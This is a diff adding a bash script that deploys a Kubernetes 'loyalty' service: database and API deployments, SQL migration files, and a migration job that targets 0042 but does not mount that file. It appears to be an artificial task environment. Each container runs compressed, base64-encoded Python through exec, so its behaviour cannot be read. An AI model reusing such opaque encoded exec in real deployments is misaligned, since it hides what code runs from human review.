@@ -1,0 +1,222 @@
+#!/usr/bin/env bash
+# Copyright 2026 Google LLC
+#
+# Licensed under the Apache License, Version 2.0 (the "License");
+# you may not use this file except in compliance with the License.
+# You may obtain a copy of the License at
+#
+#     http://www.apache.org/licenses/LICENSE-2.0
+#
+# Unless required by applicable law or agreed to in writing, software
+# distributed under the License is distributed on an "AS IS" BASIS,
+# WITHOUT WARRANTIES OR CONDITIONS OF ANY KIND, either express or implied.
+# See the License for the specific language governing permissions and
+# limitations under the License.
+
+set -euo pipefail
+
+NS=loyalty
+
+kubectl apply --server-side --field-manager=loyalty-deploy -f - <<'EOF'
+apiVersion: v1
+kind: Namespace
+metadata:
+  name: loyalty
+  labels:
+    team: loyalty
+---
+apiVersion: v1
+kind: Service
+metadata:
+  name: loyalty-db
+  namespace: loyalty
+  labels:
+    app.kubernetes.io/name: loyalty-db
+spec:
+  selector:
+    app.kubernetes.io/name: loyalty-db
+  ports:
+  - name: postgres
+    port: 5432
+    targetPort: postgres
+---
+apiVersion: apps/v1
+kind: Deployment
+metadata:
+  name: loyalty-db
+  namespace: loyalty
+  labels:
+    app.kubernetes.io/name: loyalty-db
+    app.kubernetes.io/component: database
+spec:
+  replicas: 1
+  selector:
+    matchLabels:
+      app.kubernetes.io/name: loyalty-db
+  template:
+    metadata:
+      labels:
+        app.kubernetes.io/name: loyalty-db
+        app.kubernetes.io/component: database
+    spec:
+      containers:
+      - name: postgres
+        image: python:3.12-alpine
+        imagePullPolicy: IfNotPresent
+        command: ["python", "-c", "import zlib,base64;exec(zlib.decompress(base64.b64decode('eNpVkU1rwzAMhu/+FcJQsKGEsnaDFXrZGO1g0NL2WAheojRmiZ3JTrr++9npxxb5Yr+SHlmSrhtLHqxj+nJzNvtC75A6JMY26+0eFqCNF9YlaDpN1iRH9IJvltHJx8AfZ9MHLiVjLKuUc7AS/yHJi3K4xe8WnV8pk1dIcs4gWI4FlL0iHFbFVY3m6fz3iBb9CV0giUPvdY229WI6kYO4U6krHEYTZp2YTZ6f5BAZrQnfvYv4k2HjYb17I7I0DO4Db/3thv3tS0KVa3Pcv252vXStpKrKnlLC1mGq8pww5C5gTy1e2ldYW5P6Pv3uYayhOG7+sV7OASrtPJoAB2vgfdPN4EY68EnSn0PYQb+6Uc5hBHErYyiq1pWLSJRDYK68+gwbAXcO5Bq0g1j/DN6CyvoJZNYYzLy2xvEhaScED1IsIcewkkk/grSwhKFtIdkv2eK0Xw==')))"]
+        ports:
+        - name: postgres
+          containerPort: 5432
+        readinessProbe:
+          tcpSocket:
+            port: postgres
+          initialDelaySeconds: 3
+          periodSeconds: 5
+        resources:
+          requests:
+            cpu: 50m
+            memory: 64Mi
+          limits:
+            memory: 256Mi
+---
+apiVersion: v1
+kind: Service
+metadata:
+  name: loyalty-api
+  namespace: loyalty
+  labels:
+    app.kubernetes.io/name: loyalty-api
+spec:
+  selector:
+    app.kubernetes.io/name: loyalty-api
+  ports:
+  - name: http
+    port: 80
+    targetPort: http
+---
+apiVersion: apps/v1
+kind: Deployment
+metadata:
+  name: loyalty-api
+  namespace: loyalty
+  labels:
+    app.kubernetes.io/name: loyalty-api
+    app.kubernetes.io/part-of: loyalty
+spec:
+  replicas: 2
+  selector:
+    matchLabels:
+      app.kubernetes.io/name: loyalty-api
+  template:
+    metadata:
+      labels:
+        app.kubernetes.io/name: loyalty-api
+        app.kubernetes.io/part-of: loyalty
+    spec:
+      containers:
+      - name: api
+        image: python:3.12-alpine
+        imagePullPolicy: IfNotPresent
+        command: ["python", "-c", "import zlib,base64;exec(zlib.decompress(base64.b64decode('eNp1UsGO2jAQvecrLEtITkWzqKcV0h62LVr2sAuCaK+RwRPirrFTj4HSqv/eGQIUIdaKFM/MG9vz3rPrNsQkmpTaAiFuIWa2S/3A4E/7gKcd2pXX7hyF5TukLHt9fBmJB4IV4Lc2Bl+sICn5OJ1WXJJ9IXXbyjx7G80+wFFl/jx5ZaiBLUGnk1lJWOuTusZziYH3g/uBzPNsPJmXN46dTr6fru8eyukmYPJ6DYr6smzpNKIYq4v5i68aYVyW0xn83ACmsfbGQcyHmaBloBYmVE+jUiG4+pjlZWvBmaLVqSkw6ZhwZ1Oj5F0D2qXmt8xFiB9hImizlxfH8VoEs6e5FjK8y3MBHMJNGAtWmM26RfVH8ix2CXIomAHiiiZDGzwliGmKmQcKmLq/OfG2DIY4OZ97eCaCN1UEbINHUF8Gg1t1ms5AVPJb8Al8+lzuWzgK7uxSJ7r0jp8mr5r/9+L1vbvaOih20SZQPBwpdeLehVW1BkS9goMAffFJX7DWkpwka+fSovupYzR/fipHs5e+cHq9MJoah2yZCn7ZpAZkhzay2WQPBX0HAv1KBC+GPSNFT6iOyQN97MC8L2q3weahjBvIs0sLlQ3rSe3so/khp5SU575x3iGrOkTgYp79A32xFeA=')))"]
+        env:
+        - name: APP_NAME
+          value: loyalty-api
+        - name: APP_VERSION
+          value: 3.6.4
+        - name: PORT
+          value: "8080"
+        ports:
+        - name: http
+          containerPort: 8080
+        readinessProbe:
+          httpGet:
+            path: /healthz
+            port: http
+          initialDelaySeconds: 3
+          periodSeconds: 5
+        resources:
+          requests:
+            cpu: 50m
+            memory: 64Mi
+          limits:
+            memory: 128Mi
+---
+apiVersion: v1
+kind: ConfigMap
+metadata:
+  name: loyalty-migrations
+  namespace: loyalty
+  labels:
+    app.kubernetes.io/name: loyalty-migrate
+data:
+  0038_create_reward_ledger.sql: |
+    CREATE TABLE reward_ledger (id bigserial PRIMARY KEY, member_id bigint NOT NULL, points integer NOT NULL, created_at timestamptz NOT NULL DEFAULT now());
+  0039_add_member_tier.sql: |
+    ALTER TABLE members ADD COLUMN tier text NOT NULL DEFAULT 'bronze';
+  0040_backfill_member_tier.sql: |
+    UPDATE members SET tier = 'silver' WHERE lifetime_points >= 5000;
+    UPDATE members SET tier = 'gold' WHERE lifetime_points >= 20000;
+  0041_reward_ledger_member_idx.sql: |
+    CREATE INDEX reward_ledger_member_idx ON reward_ledger (member_id, created_at);
+  0042_add_tier_index.sql: |
+    CREATE INDEX members_tier_idx ON members (tier);
+    ALTER TABLE reward_ledger ADD COLUMN expires_at timestamptz;
+EOF
+
+kubectl -n "$NS" rollout status deployment/loyalty-db --timeout=180s
+kubectl -n "$NS" rollout status deployment/loyalty-api --timeout=180s
+
+if ! kubectl -n "$NS" get job loyalty-migrate-0042 >/dev/null 2>&1; then
+kubectl create -f - <<'EOF'
+apiVersion: batch/v1
+kind: Job
+metadata:
+  name: loyalty-migrate-0042
+  namespace: loyalty
+  labels:
+    app.kubernetes.io/name: loyalty-migrate
+    app.kubernetes.io/part-of: loyalty
+    app.kubernetes.io/version: 3.7.0
+spec:
+  backoffLimit: 2
+  template:
+    metadata:
+      labels:
+        app.kubernetes.io/name: loyalty-migrate
+        app.kubernetes.io/part-of: loyalty
+    spec:
+      restartPolicy: Never
+      containers:
+      - name: migrate
+        image: python:3.12-alpine
+        imagePullPolicy: IfNotPresent
+        command: ["python", "-c", "import zlib,base64;exec(zlib.decompress(base64.b64decode('eNqFlGtv2jAUhr/nV1iWkGwVQunlS1ZUsQ1pk7qLaPeJMmSSE/Dm2Knt0PLvd5wQCm3pUCXqy3n9+H2PkUVprCfCLkthHUSyGRvX/md3c86kf8HvRhsXRSUZ7krjkV1WBWj/M4ws41EZiyybi+00o71eJi3tkgxyUSk/pP1CLq3w0mhH39rucQAeKyw8VNJCNryzFbwpLLxYCAd76sbFoNfSGh2jCKOfR3ejj6Pb8fzX5Aa3Ucp5JJC/jGv8IOcQOipwzkJcCJ+umKWlcX5pwSX9Ppv+TvqzE55cs/vshF/32f3jCUctEbfn82iF+7skWIQoC9Qq4qU1VckGvEsk0rbjM06MJZcX52e40E6e4+Vs2EWV2QjlN73GIkhIarSG1Eu9JN6Qjks6Wb/jKOkQdngmyuWqcqutWd5ukojgp8kvTi2g3ryVM5rt1WOtlwWYyg8veZwq4wA9gacUSk/G9RdWEOEINKJHaYXWJnSPSFekdSchDTAcEtZwG4zrSXq0JUorazFX9O5lhrefvoy/jeYhxpuv38chxtPTiwH9r2uQfSCtrEtXUAhEW0sXLtMwbVcPyXKpwCGHQ2sgYznJMbIcYwxkSjqPDc0wfWk5kbiKtJl7lH7FaOweVGgxPCYoTPPYlQrvR+dIPeDT09mzWH3M7OgdOhnZPZRmbyjCDtiiMwWa1fO87kVp0Rf8i/8Y2S68aAqEFXHzvEjICfUC6PuZjieTHxOyrdqzr1bITaWzhguBcL/DX5W1kEosVB08r1HbU3eg4dhpbzAL/tVegXJAqDYaKH/dJ8fYxAIjwrfRbeNVkCOAfy/dg74bYNoHeTReWMzudXT1EgK3LXWF+66GO0ub0ndxy1JtwlNu8PJDsGNV26tp8/h8s2dD9xX+Aa0n5z8=')))"]
+        args: ["--dir", "/migrations", "--target", "0042"]
+        env:
+        - name: DATABASE_URL
+          value: postgres://loyalty-db:5432/loyalty
+        resources:
+          requests:
+            cpu: 50m
+            memory: 64Mi
+          limits:
+            memory: 128Mi
+        volumeMounts:
+        - name: migrations
+          mountPath: /migrations
+          readOnly: true
+      volumes:
+      - name: migrations
+        configMap:
+          name: loyalty-migrations
+          items:
+          - key: 0038_create_reward_ledger.sql
+            path: 0038_create_reward_ledger.sql
+          - key: 0039_add_member_tier.sql
+            path: 0039_add_member_tier.sql
+          - key: 0040_backfill_member_tier.sql
+            path: 0040_backfill_member_tier.sql
+          - key: 0041_reward_ledger_member_idx.sql
+            path: 0041_reward_ledger_member_idx.sql
+EOF
+fi
